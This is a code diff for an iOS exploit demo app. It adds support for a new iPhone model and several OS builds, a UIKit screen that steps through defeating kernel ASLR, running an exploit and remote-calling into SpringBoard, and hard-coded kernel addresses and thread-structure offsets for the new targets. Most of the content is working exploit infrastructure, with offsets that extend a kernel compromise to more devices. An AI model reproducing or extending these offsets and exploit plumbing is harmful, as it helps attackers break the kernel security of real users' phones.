@@ -1,0 +1,348 @@
+--- a/demo/app/demo_run.m
++++ b/demo/app/demo_run.m
+@@ -141,7 +141,8 @@
+             info.kernelSlide, info.kernelBase]);
+ 
+         BOOL x1RemoteCall = target == RCDemoTargetDuo24A94425 ||
+-            target == RCDemoTargetX1Phone24A446;
++            target == RCDemoTargetX1Phone24A446 ||
++            target == RCDemoTargetX1PhoneAir;
+         BOOL passed = x1RemoteCall ? RunDuo(report) :
+             RunLegacy(info, report);
+         report(passed ? DemoPhaseDone : DemoPhaseFailed);
+--- a/demo/app/demo_target.h
++++ b/demo/app/demo_target.h
+@@ -7,6 +7,7 @@
+     RCDemoTargetLegacy24B156,
+     RCDemoTargetDuo24A94425,
+     RCDemoTargetX1Phone24A446,
++    RCDemoTargetX1PhoneAir,
+ };
+ 
+ FOUNDATION_EXPORT RCDemoTarget RCDemoCurrentTarget(
+--- a/demo/app/demo_target.m
++++ b/demo/app/demo_target.m
+@@ -35,5 +35,12 @@
+         [build isEqualToString:@"24A446"]) {
+         return RCDemoTargetX1Phone24A446;
+     }
++    if ([machine isEqualToString:@"iPhone18,4"] &&
++        ([build isEqualToString:@"24A437"] ||
++         [build isEqualToString:@"24A446"] ||
++         [build isEqualToString:@"24B119"] ||
++         [build isEqualToString:@"24B156"])) {
++        return RCDemoTargetX1PhoneAir;
++    }
+     return RCDemoTargetUnsupported;
+ }
+--- a/demo/app/demo_ui.m
++++ b/demo/app/demo_ui.m
+@@ -0,0 +1,194 @@
++#import <UIKit/UIKit.h>
++#import <stdlib.h>
++#import <unistd.h>
++
++#import "bridging_header.h"
++
++/*
++ * UIKit replacement for the original SwiftUI ContentView/DemoApp pair.
++ * The remote-call engine and phase callback are unchanged; this file only
++ * provides the button, status text, auto-run argument and post-success
++ * suspend/exit behaviour of the SwiftUI demo.
++ */
++
++@interface DemoViewController : UIViewController
++@property (nonatomic, strong) UIButton *runButton;
++@property (nonatomic, assign) DemoPhase phase;
++@property (nonatomic, assign) BOOL autoStarted;
++@end
++
++@implementation DemoViewController
++
++- (BOOL)isEnabled
++{
++    return self.phase == DemoPhaseIdle || self.phase == DemoPhaseDone ||
++        self.phase == DemoPhaseFailed;
++}
++
++- (BOOL)isBlue
++{
++    return self.phase == DemoPhaseIdle || self.phase == DemoPhaseDone;
++}
++
++- (NSString *)titleForPhase:(DemoPhase)phase
++{
++    switch (phase) {
++        case DemoPhaseIdle: return @"do it";
++        case DemoPhaseFailed: return @"failed — reboot and try again";
++        case DemoPhaseKASLR: return @"defeating kASLR...";
++        case DemoPhaseExploit: return @"running exploit...";
++        case DemoPhaseFind: return @"finding SpringBoard...";
++        case DemoPhaseRemoteCall: return @"remotecalling... (1/3)";
++        case DemoPhaseRemoteCall2: return @"remotecalling... (2/3)";
++        case DemoPhaseRemoteCall3: return @"remotecalling... (3/3)";
++        case DemoPhaseDone: return @"done!";
++    }
++    return @"do it";
++}
++
++- (void)viewDidLoad
++{
++    [super viewDidLoad];
++    self.title = @"Demo";
++    self.navigationItem.largeTitleDisplayMode = UINavigationItemLargeTitleDisplayModeNever;
++    self.view.backgroundColor = UIColor.systemBackgroundColor;
++
++    self.runButton = [UIButton buttonWithType:UIButtonTypeSystem];
++    self.runButton.translatesAutoresizingMaskIntoConstraints = NO;
++    self.runButton.titleLabel.font = [UIFont systemFontOfSize:17
++                                                   weight:UIFontWeightRegular];
++    self.runButton.titleLabel.adjustsFontSizeToFitWidth = YES;
++    self.runButton.titleLabel.minimumScaleFactor = 0.6;
++    [self.runButton addTarget:self action:@selector(run)
++             forControlEvents:UIControlEventTouchUpInside];
++    [self.view addSubview:self.runButton];
++
++    [NSLayoutConstraint activateConstraints:@[
++        [self.runButton.centerXAnchor constraintEqualToAnchor:self.view.centerXAnchor],
++        [self.runButton.centerYAnchor constraintEqualToAnchor:self.view.centerYAnchor],
++        [self.runButton.leadingAnchor constraintGreaterThanOrEqualToAnchor:
++            self.view.safeAreaLayoutGuide.leadingAnchor constant:16],
++        [self.runButton.trailingAnchor constraintLessThanOrEqualToAnchor:
++            self.view.safeAreaLayoutGuide.trailingAnchor constant:-16],
++    ]];
++    [self updateUI];
++}
++
++- (void)viewDidAppear:(BOOL)animated
++{
++    [super viewDidAppear:animated];
++    if (self.autoStarted ||
++        ![NSProcessInfo.processInfo.arguments containsObject:@"--auto-run"]) {
++        return;
++    }
++    self.autoStarted = YES;
++    __weak DemoViewController *weakSelf = self;
++    dispatch_after(dispatch_time(DISPATCH_TIME_NOW, 500 * NSEC_PER_MSEC),
++                   dispatch_get_main_queue(), ^{
++        [weakSelf run];
++    });
++}
++
++- (void)updateUI
++{
++    UIColor *color = self.isBlue ? UIColor.systemBlueColor : UIColor.labelColor;
++    [self.runButton setTitle:[self titleForPhase:self.phase]
++                    forState:UIControlStateNormal];
++    [self.runButton setTitleColor:color forState:UIControlStateNormal];
++    self.runButton.enabled = self.isEnabled;
++}
++
++- (void)setPhase:(DemoPhase)phase
++{
++    _phase = phase;
++    [self updateUI];
++}
++
++- (void)run
++{
++    if (!self.isEnabled) return;
++    self.phase = DemoPhaseKASLR;
++    UIApplication.sharedApplication.idleTimerDisabled = YES;
++
++    __weak DemoViewController *weakSelf = self;
++    RemoteCallRun(^(DemoPhase newPhase) {
++        dispatch_async(dispatch_get_main_queue(), ^{
++            DemoViewController *strongSelf = weakSelf;
++            if (!strongSelf) return;
++            strongSelf.phase = newPhase;
++            if (newPhase == DemoPhaseFailed) {
++                UIApplication.sharedApplication.idleTimerDisabled = NO;
++            } else if (newPhase == DemoPhaseDone) {
++                dispatch_after(dispatch_time(DISPATCH_TIME_NOW,
++                                             1000 * NSEC_PER_MSEC),
++                               dispatch_get_main_queue(), ^{
++                    DemoViewController *doneSelf = weakSelf;
++                    if (!doneSelf) return;
++                    SEL suspend = NSSelectorFromString(@"suspend");
++                    if ([UIApplication.sharedApplication respondsToSelector:suspend]) {
++                        [UIApplication.sharedApplication performSelector:suspend];
++                    }
++                    dispatch_after(dispatch_time(DISPATCH_TIME_NOW,
++                                                 500 * NSEC_PER_MSEC),
++                                   dispatch_get_main_queue(), ^{
++                        exit(0);
++                    });
++                });
++            }
++        });
++    });
++}
++
++@end
++
++
++@interface DemoSceneDelegate : UIResponder <UIWindowSceneDelegate>
++@property (nonatomic, strong) UIWindow *window;
++@end
++
++@implementation DemoSceneDelegate
++
++- (void)scene:(UIScene *)scene
++    willConnectToSession:(UISceneSession *)session
++                 options:(UISceneConnectionOptions *)options
++{
++    (void)session;
++    (void)options;
++    if (![scene isKindOfClass:UIWindowScene.class]) return;
++
++    UIWindowScene *windowScene = (UIWindowScene *)scene;
++    self.window = [[UIWindow alloc] initWithWindowScene:windowScene];
++    self.window.frame = windowScene.coordinateSpace.bounds;
++    DemoViewController *root = [DemoViewController new];
++    UINavigationController *navigation =
++        [[UINavigationController alloc] initWithRootViewController:root];
++    self.window.rootViewController = navigation;
++    [self.window makeKeyAndVisible];
++}
++
++@end
++
++
++@interface DemoAppDelegate : UIResponder <UIApplicationDelegate>
++@end
++
++@implementation DemoAppDelegate
++
++- (BOOL)application:(UIApplication *)application
++    didFinishLaunchingWithOptions:(NSDictionary *)options
++{
++    (void)application;
++    (void)options;
++    return YES;
++}
++
++@end
++
++
++int main(int argc, char *argv[])
++{
++    @autoreleasepool {
++        return UIApplicationMain(argc, argv, nil,
++            NSStringFromClass(DemoAppDelegate.class));
++    }
++}
+--- a/demo/app/remotecall/offsets_24a94425.h
++++ b/demo/app/remotecall/offsets_24a94425.h
+@@ -197,6 +197,30 @@
+ };
+ 
+ /*
++ * A19 Pro / H18 thread layout shared by the iPhone Air profiles.  Derived
++ * from the exact iPhone Air kernelcaches and cross-checked against the
++ * hardware-validated iPhone18,2 H18 layouts: the same thread fields appear
++ * at the same offsets in get_thread_ro, the create-port path, guard delivery,
++ * shared_region_update_task and machine_switch_context.
++ */
++static inline void KRWDuoApplyH18ThreadLayout(KRWDuoRemoteCallOffsets *offsets)
++{
++    offsets->thread_control_port = 0x458;
++    offsets->thread_t_tro = 0x420;
++    offsets->thread_task_threads = 0x410;
++    offsets->thread_mutex_lck_mtx_data = 0x448;
++    offsets->thread_ctid = 0x4f8;
++    offsets->thread_ipc_active = 0x43b;
++    offsets->thread_ast = 0x43c;
++    offsets->thread_size = 0x5e0;
++    offsets->thread_zone_element_size = 0x7e0;
++    offsets->thread_mach_exc_os_reason = 0x3c0;
++    offsets->thread_mach_exc_type = 0x3c4;
++    offsets->thread_mach_exc_code = 0x3c8;
++    offsets->thread_mach_exc_subcode = 0x3d0;
++}
++
++/*
+  * The iPhone19,2 / 24A446 kernel has the same arm64e.x1 structure layout as
+  * iPhone19,4 / 24A94425.  The corresponding code sites are instruction-for-
+  * instruction matches at a -0x4000 VM shift.  Only these two late __DATA
+@@ -208,6 +232,10 @@
+     KRWDuoRemoteCallTargetUnsupported = 0,
+     KRWDuoRemoteCallTarget24A94425,
+     KRWDuoRemoteCallTarget24A446,
++    KRWDuoRemoteCallTargetAir24A437,
++    KRWDuoRemoteCallTargetAir24A446,
++    KRWDuoRemoteCallTargetAir24B119,
++    KRWDuoRemoteCallTargetAir24B156,
+ } KRWDuoRemoteCallTarget;
+ 
+ static inline int KRWDuoSystemValueEquals(const char *name,
+@@ -234,6 +262,18 @@
+         } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone19,2") &&
+                    KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
+             target = KRWDuoRemoteCallTarget24A446;
++        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone18,4") &&
++                   KRWDuoSystemValueEquals("kern.osversion", "24A437")) {
++            target = KRWDuoRemoteCallTargetAir24A437;
++        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone18,4") &&
++                   KRWDuoSystemValueEquals("kern.osversion", "24A446")) {
++            target = KRWDuoRemoteCallTargetAir24A446;
++        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone18,4") &&
++                   KRWDuoSystemValueEquals("kern.osversion", "24B119")) {
++            target = KRWDuoRemoteCallTargetAir24B119;
++        } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone18,4") &&
++                   KRWDuoSystemValueEquals("kern.osversion", "24B156")) {
++            target = KRWDuoRemoteCallTargetAir24B156;
+         } else {
+             target = KRWDuoRemoteCallTargetUnsupported;
+         }
+@@ -259,6 +299,50 @@
+         });
+         return &offsets;
+     }
++    if (target == KRWDuoRemoteCallTargetAir24A437 ||
++        target == KRWDuoRemoteCallTargetAir24A446) {
++        static dispatch_once_t once;
++        static KRWDuoRemoteCallOffsets offsets;
++        dispatch_once(&once, ^{
++            offsets = kKRWDuoRemoteCallOffsets24A94425;
++            /*
++             * iPhone Air / 24A437 and 24A446 have identical RemoteCall
++             * globals.  proc_iterate starts at 0xfffffe000b159554 and loads
++             * allproc at +0xfc; proc_find starts at 0xfffffe000b151bf8 and
++             * loads the PID descriptor at +0x9c; convert_port_to_task starts
++             * at 0xfffffe000ac29328 and loads the policy pointer at +0x6c.
++             * shared_region_update_task starts at 0xfffffe000ad53948 and
++             * stores the slide at task+0x644.
++             */
++            offsets.allproc = UINT64_C(0xfffffe000b7f8840);
++            offsets.pid_hash_descriptor = UINT64_C(0xfffffe000b8af618);
++            offsets.platform_task_policy = UINT64_C(0xfffffe0007ea5600);
++            offsets.task_shared_region_slide = 0x644;
++            KRWDuoApplyH18ThreadLayout(&offsets);
++        });
++        return &offsets;
++    }
++    if (target == KRWDuoRemoteCallTargetAir24B119 ||
++        target == KRWDuoRemoteCallTargetAir24B156) {
++        static dispatch_once_t once;
++        static KRWDuoRemoteCallOffsets offsets;
++        dispatch_once(&once, ^{
++            offsets = kKRWDuoRemoteCallOffsets24A94425;
++            /*
++             * iPhone Air / 24B119 and 24B156 have identical RemoteCall
++             * globals.  proc_iterate starts at 0xfffffe000b1b3838; proc_find
++             * starts at 0xfffffe000b1ac248; convert_port_to_task starts at
++             * 0xfffffe000ac7e6e0; shared_region_update_task starts at
++             * 0xfffffe000ada96a0 and stores the slide at task+0x640.
++             */
++            offsets.allproc = UINT64_C(0xfffffe000b854940);
++            offsets.pid_hash_descriptor = UINT64_C(0xfffffe000b90b7f8);
++            offsets.platform_task_policy = UINT64_C(0xfffffe0007eb9600);
++            offsets.task_shared_region_slide = 0x640;
++            KRWDuoApplyH18ThreadLayout(&offsets);
++        });
++        return &offsets;
++    }
+     return NULL;
+ }
+ 
